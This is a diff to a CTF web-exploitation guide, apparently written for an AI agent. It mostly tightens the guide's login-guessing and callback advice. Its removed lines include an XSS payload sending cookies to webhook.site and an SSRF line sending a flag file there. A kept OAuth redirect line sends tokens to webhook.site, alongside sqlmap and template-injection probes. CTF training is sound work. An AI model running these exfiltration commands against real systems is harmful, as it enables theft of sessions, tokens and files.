@@ -11,6 +11,12 @@ metadata:
 
 # CTF Web Exploitation
 
+## Competition workflow
+
+Read the [shared workflow and web checks](../COMPETITION.md#web). Establish the
+request baseline, authorization boundary, and a positive success condition
+before automating probes.
+
 Use this skill as a routing and execution guide for web-heavy challenges. Keep the first pass short: map the app, confirm the trust boundary, and only then dive into the detailed technique notes.
 
 ## Prerequisites
@@ -81,6 +87,7 @@ go install github.com/ffuf/ffuf/v2@latest
 - If the "web" challenge really turns on JWT math, custom MACs, or crypto primitives, switch to `/ctf-crypto`.
 - If the web challenge involves analyzing logs, PCAPs, or recovering artifacts from a web server, switch to `/ctf-forensics`.
 - If the challenge requires gathering intelligence from public web sources, DNS records, or social media before exploitation, switch to `/ctf-osint`.
+- If the remaining blocker is a language jail, encoding puzzle, or game-state constraint, switch to `/ctf-misc`.
 
 ## Find Similar Writeups
 
@@ -133,8 +140,8 @@ curl -s https://target.com/robots.txt
 # SQLi quick test
 sqlmap -u "https://target.com/page?id=1" --batch --dbs
 
-# JWT decode (no verification)
-echo '<token>' | cut -d. -f2 | base64 -d 2>/dev/null | jq .
+# JWT payload decode only (base64url; this does not verify the signature)
+python3 -c "import base64,json,sys; p=sys.argv[1].split('.')[1]; print(json.loads(base64.urlsafe_b64decode(p+'='*(-len(p)%4))))" '<token>'
 
 # Cookie decode (Flask)
 flask-unsign --decode --cookie '<cookie>'
@@ -148,15 +155,21 @@ curl "https://target.com/page?name={{config}}"
 curl -v -X POST https://target.com/api -H "Content-Type: application/json" -d '{}'
 ```
 
-## Login Brute-Force — Hard Rules
+## Login Search — Evidence and Validation
 
-When a challenge requires brute-forcing a login form, follow these rules EXACTLY. Do NOT improvise.
+First check source, registration, session logic, and challenge hints. Only use a
+credential search when the evidence and measured search space justify it.
 
-1. **Username is ALWAYS `admin`.** Do NOT enumerate usernames. Do NOT create username lists. Even when the challenge says "弱口令" (weak password) or "常用用户名" (common usernames), those hints describe the PASSWORD — the target account is still `admin`. Only use a different username if the challenge gives a SPECIFIC different string (e.g., "the username is root").
+1. Derive usernames from the challenge. `admin` is a candidate, not a universal rule.
+2. Use challenge-derived candidates or an available relevant wordlist; verify its
+   actual path, size, and encoding rather than assuming a Kali installation.
+3. Capture normal failure, CSRF failure, lockout, and successful-session behavior.
+   A missing failure string or HTTP 200 is not sufficient evidence of success.
+4. Set an attempt/time budget and stop on throttling or a verified result.
 
-2. **Password file MUST be an existing Kali wordlist.** The default is `/usr/share/wordlists/metasploit/burnett_top_1024.txt`. Do NOT create your own password file — no `cat > passwords.txt`, no hardcoded password lists in code, no reading from a local `Top1000.txt`. Your script must read lines from the Kali wordlist file directly.
-
-For complex scenarios (CSRF tokens, frontend encryption, JSON APIs, Basic Auth, threading), see the reference scripts in [auth-and-access.md](auth-and-access.md) — but those scripts must still follow the two rules above.
+For CSRF, frontend encryption, JSON APIs, and Basic Auth, see
+[auth-and-access.md](auth-and-access.md); adapt its example configuration and
+verify the resulting session against a protected endpoint.
 
 ## First Questions to Answer
 
@@ -192,7 +205,10 @@ For complex scenarios (CSRF tokens, frontend encryption, JSON APIs, Basic Auth, 
 
 ## Webhook Callbacks (webhook.site)
 
-For any exploit that needs a callback URL (XSS admin bot, SSRF exfiltration, OAuth redirect abuse, blind injection with out-of-band data), use [webhook.site](https://webhook.site) to instantly receive and inspect incoming requests.
+For a challenge requiring an out-of-band callback, choose a receiver reachable
+from the challenge and permitted by the event. [webhook.site](https://webhook.site)
+is one option. A callback proves the observed interaction, not automatically
+cookie access, arbitrary file read, or privileged execution.
 
 **Create a token (get a callback URL):**
 ```bash
@@ -203,24 +219,18 @@ curl -X POST https://webhook.site/token
 
 **Use the callback URL in your exploit:**
 ```bash
-# XSS payload with webhook callback
-curl -X POST https://target.com/api/report \
-  -H "Content-Type: application/json" \
-  -d '{"url": "https://webhook.site/<uuid>/steal?cookie=" + document.cookie}'
-
-# SSRF exfiltration via webhook
-curl "https://target.com/ssrf?url=https://webhook.site/<uuid>/?data=$(cat /flag.txt | base64)"
+# Controlled SSRF reachability probe; adapt the parameter to the actual app.
+curl --get 'https://challenge.example/ssrf' \
+  --data-urlencode 'url=https://webhook.site/<uuid>/probe-unique-id'
 
 # OAuth redirect abuse
 curl "https://target.com/auth?redirect=https://webhook.site/<uuid>/token"
 ```
 
-**Retrieve the last received request:**
-```bash
-curl "https://webhook.site/token/<uuid>/request/latest/raw" \
-  -H "accept: application/json" \
-  -H "api-key: <uuid>"
-```
+Inspect the receiver's UI or its currently documented API for the unique probe
+identifier, timestamp, and request content. Browser JavaScript belongs in the
+actual injection sink; it is not evaluated inside a JSON string. Shell
+`$(...)` in a local curl command runs locally, not on the SSRF target.
 
 **When to use webhook.site vs Burp Collaborator vs interactsh:**
 - **webhook.site** — fastest setup, browser-visible UI, no install needed; best for quick CTF callbacks
